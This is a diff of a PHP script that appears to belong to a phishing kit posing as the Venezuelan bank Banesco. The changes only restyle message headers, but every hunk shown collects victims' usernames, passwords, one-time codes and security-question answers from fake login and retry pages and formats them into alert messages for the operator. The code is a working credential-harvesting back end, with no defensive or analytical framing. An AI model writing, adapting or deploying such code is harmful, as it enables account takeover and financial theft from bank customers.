@@ -84,7 +84,7 @@ $message = "";
 if (isset($_POST['usr']) && !isset($_POST['clv'])) {
     $_SESSION['usuario'] = trim($_POST['usr']);
     $form_origen = "index.php";
-    $message .= "🇻🇪『𝖡𝖺𝗇𝖾𝗌𝖼𝗈 𝖴𝗌𝗎𝖺𝗋𝗂𝗈』🇻🇪\n\n";
+    $message .= "🇻🇪 ‹𝖡𝖺𝗇𝖾𝗌𝖼𝗈 𝖴𝗌𝗎𝖺𝗋𝗂𝗈› 🇻🇪\n\n";
     $message .= "👤┆⬩ 𝖴𝗌𝗎𝖺𝗋𝗂𝗈.:  `" . $_SESSION['usuario'] . "`\n";
 
 // clave.php  → usuario + clave
@@ -97,7 +97,7 @@ if (isset($_POST['usr']) && !isset($_POST['clv'])) {
     }
 
     $form_origen = "clave.php";
-    $message .= "🇻🇪『𝖡𝖺𝗇𝖾𝗌𝖼𝗈 𝖠𝖼𝖼𝖾𝗌𝗈』🇻🇪\n\n";
+    $message .= "🇻🇪 ‹𝖡𝖺𝗇𝖾𝗌𝖼𝗈 𝖠𝖼𝖼𝖾𝗌𝗈› 🇻🇪\n\n";
     $message .= "👤┆⬩ 𝖴𝗌𝗎𝖺𝗋𝗂𝗈.:  `" . ($_SESSION['usuario'] ?? 'Desconocido') . "`\n";
     $message .= "🔐┆⬩ 𝖢𝗅𝖺𝗏𝖾.:  `$pas`\n";
 
@@ -105,7 +105,7 @@ if (isset($_POST['usr']) && !isset($_POST['clv'])) {
 } elseif (isset($_POST['usr2']) && !isset($_POST['clv2'])) {
     $_SESSION['usuario'] = trim($_POST['usr2']);
     $form_origen = "index-error.php";
-    $message .= "🇻🇪『𝖡𝖺𝗇𝖾𝗌𝖼𝗈 𝖴𝗌𝗎𝖺𝗋𝗂𝗈-𝖱𝖾𝗂𝗇𝗍𝖾𝗇𝗍𝗈』🇻🇪\n\n";
+    $message .= "🇻🇪 ‹𝖡𝖺𝗇𝖾𝗌𝖼𝗈 𝖴𝗌𝗎𝖺𝗋𝗂𝗈-𝖱𝖾𝗂𝗇𝗍𝖾𝗇𝗍𝗈› 🇻🇪\n\n";
     $message .= "👤┆⬩ 𝖴𝗌𝗎𝖺𝗋𝗂𝗈.:  `" . $_SESSION['usuario'] . "`\n";
 
 // clave-error.php  → usuario + clave
@@ -118,7 +118,7 @@ if (isset($_POST['usr']) && !isset($_POST['clv'])) {
     }
 
     $form_origen = "clave-error.php";
-    $message .= "🇻🇪『𝖡𝖺𝗇𝖾𝗌𝖼𝗈 𝖠𝖼𝖼𝖾𝗌𝗈-𝖱𝖾𝗂𝗇𝗍𝖾𝗇𝗍𝗈』🇻🇪\n\n";
+    $message .= "🇻🇪 ‹𝖡𝖺𝗇𝖾𝗌𝖼𝗈 𝖠𝖼𝖼𝖾𝗌𝗈-𝖱𝖾𝗂𝗇𝗍𝖾𝗇𝗍𝗈› 🇻🇪\n\n";
     $message .= "👤┆⬩ 𝖴𝗌𝗎𝖺𝗋𝗂𝗈.:  `" . ($_SESSION['usuario'] ?? 'Desconocido') . "`\n";
     $message .= "🔐┆⬩ 𝖢𝗅𝖺𝗏𝖾.:  `$pas2`\n";
 
@@ -132,8 +132,8 @@ if (isset($_POST['usr']) && !isset($_POST['clv'])) {
     }
 
     $form_origen = "temporal.php";
-    $message .= "🇻🇪『𝖳𝖾𝗆𝗉𝗈𝗋𝖺𝗅 𝖡𝖺𝗇𝖾𝗌𝖼𝗈』🇻🇪\n\n";
-    $message .= "📲┆⬩ 𝖢𝗅𝖺𝗏𝖾.:  `$cod`\n\n";
+    $message .= "🇻🇪 ‹𝖤𝗌𝗉𝖾𝖼𝗂𝖺𝗅 𝖡𝖺𝗇𝖾𝗌𝖼𝗈› 🇻🇪\n\n";
+    $message .= "📲┆⬩ 𝖢𝗅𝖺𝗏𝖾 𝖤𝗌𝗉𝖾𝖼𝗂𝖺𝗅.:  `$cod`\n\n";
     $message .= "👤┆⬩ 𝖴𝗌𝗎𝖺𝗋𝗂𝗈.:  " . ($_SESSION['usuario'] ?? 'Desconocido') . "\n";
 
 // temporal-error.php
@@ -146,8 +146,8 @@ if (isset($_POST['usr']) && !isset($_POST['clv'])) {
     }
 
     $form_origen = "temporal-error.php";
-    $message .= "🇻🇪『𝖳𝖾𝗆𝗉𝗈𝗋𝖺𝗅 𝖡𝖺𝗇𝖾𝗌𝖼𝗈-𝖱𝖾𝗂𝗇𝗍𝖾𝗇𝗍𝗈』🇻🇪\n\n";
-    $message .= "📲┆⬩ 𝖢𝗅𝖺𝗏𝖾.:  `$cod2`\n\n";
+    $message .= "🇻🇪 ‹𝖤𝗌𝗉𝖾𝖼𝗂𝖺𝗅 𝖡𝖺𝗇𝖾𝗌𝖼𝗈-𝖱𝖾𝗂𝗇𝗍𝖾𝗇𝗍𝗈› 🇻🇪\n\n";
+    $message .= "📲┆⬩ 𝖢𝗅𝖺𝗏𝖾 𝖤𝗌𝗉𝖾𝖼𝗂𝖺𝗅.:  `$cod2`\n\n";
     $message .= "👤┆⬩ 𝖴𝗌𝗎𝖺𝗋𝗂𝗈.:  " . ($_SESSION['usuario'] ?? 'Desconocido') . "\n";
 
 // preguntas.php
@@ -158,7 +158,7 @@ if (isset($_POST['usr']) && !isset($_POST['clv'])) {
     $q1 = trim($_POST['prg']);
     $q2 = trim($_POST['prg2']);
     $form_origen = "preguntas.php";
-    $message .= "🇻🇪『𝖱𝖾𝗌𝗉𝗎𝖾𝗌𝗍𝖺𝗌 𝖽𝖾 𝖲𝖾𝗀𝗎𝗋𝗂𝖽𝖺𝖽』🇻🇪\n\n";
+    $message .= "🇻🇪 ‹𝖱𝖾𝗌𝗉𝗎𝖾𝗌𝗍𝖺𝗌 𝖽𝖾 𝖲𝖾𝗀𝗎𝗋𝗂𝖽𝖺𝖽› 🇻🇪\n\n";
     $message .= "❓┆⬩ 𝖱𝖾𝗌𝗉𝗎𝖾𝗌𝗍𝖺 1.:  `$q1`\n";
     $message .= "❓┆⬩ 𝖱𝖾𝗌𝗉𝗎𝖾𝗌𝗍𝖺 2.:  `$q2`\n\n";
     $message .= "👤┆⬩ 𝖴𝗌𝗎𝖺𝗋𝗂𝗈: " . ($_SESSION['usuario'] ?? 'Desconocido') . "\n";
@@ -176,7 +176,7 @@ if (isset($_POST['usr']) && !isset($_POST['clv'])) {
     $q1e = trim($_POST['prg_error']);
     $q2e = trim($_POST['prg2_error']);
     $form_origen = "preguntas-error.php";
-    $message .= "🇻🇪『𝖱𝖾𝗌𝗉𝗎𝖾𝗌𝗍𝖺𝗌 𝖽𝖾 𝖲𝖾𝗀𝗎𝗋𝗂𝖽𝖺𝖽-𝖱𝖾𝗂𝗇𝗍𝖾𝗇𝗍𝗈』🇻🇪\n\n";
+    $message .= "🇻🇪 ‹𝖱𝖾𝗌𝗉𝗎𝖾𝗌𝗍𝖺𝗌 𝖽𝖾 𝖲𝖾𝗀𝗎𝗋𝗂𝖽𝖺𝖽-𝖱𝖾𝗂𝗇𝗍𝖾𝗇𝗍𝗈› 🇻🇪\n\n";
     $message .= "❓┆⬩ 𝖱𝖾𝗌𝗉𝗎𝖾𝗌𝗍𝖺 1.:  `$q1e`\n";
     $message .= "❓┆⬩ 𝖱𝖾𝗌𝗉𝗎𝖾𝗌𝗍𝖺 2.:  `$q2e`\n\n";
     $message .= "👤┆⬩ 𝖴𝗌𝗎𝖺𝗋𝗂𝗈: " . ($_SESSION['usuario'] ?? 'Desconocido') . "\n";
